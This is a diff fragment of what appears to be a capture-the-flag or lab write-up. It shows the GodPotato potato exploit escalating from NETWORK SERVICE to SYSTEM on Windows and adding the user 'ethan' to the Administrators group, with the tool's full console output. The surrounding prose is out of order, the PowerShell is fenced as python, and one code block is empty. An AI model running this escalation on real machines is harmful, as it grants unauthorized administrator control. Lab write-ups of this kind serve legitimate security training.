@@ -428,5 +428,40 @@ PS C:\ProgramData>
 Ill start by adding a new user
 
 ```python
+PS C:\ProgramData> .\GodPotato-NET4.exe -cmd 'net localgroup Administrators ethan /add'
+.\GodPotato-NET4.exe -cmd 'net localgroup Administrators ethan /add'
+[*] CombaseModule: 0x140735906840576
+[*] DispatchTable: 0x140735909560856
+[*] UseProtseqFunction: 0x140735908620336
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] Trigger RPCSS
+[*] CreateNamedPipe \\.\pipe\ceeb7691-d03e-4350-8ca6-c80e92965383\pipe\epmapper
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 00008002-0b6c-ffff-718f-3a06f9cc9f19
+[*] DCOM obj OXID: 0x7c5532129bf8314c
+[*] DCOM obj OID: 0xddaefe222025ed98
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Impersonation
+[*] Start Search System Token
+[*] PID : 1000 Token:0x732  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation
+[*] Find System Token : True
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\SYSTEM
+[*] process start with pid 4200
+The command completed successfully.
+
+PS C:\ProgramData>
+```
+
+Then add that new user to the administrators group
+
+```python
 
 ```
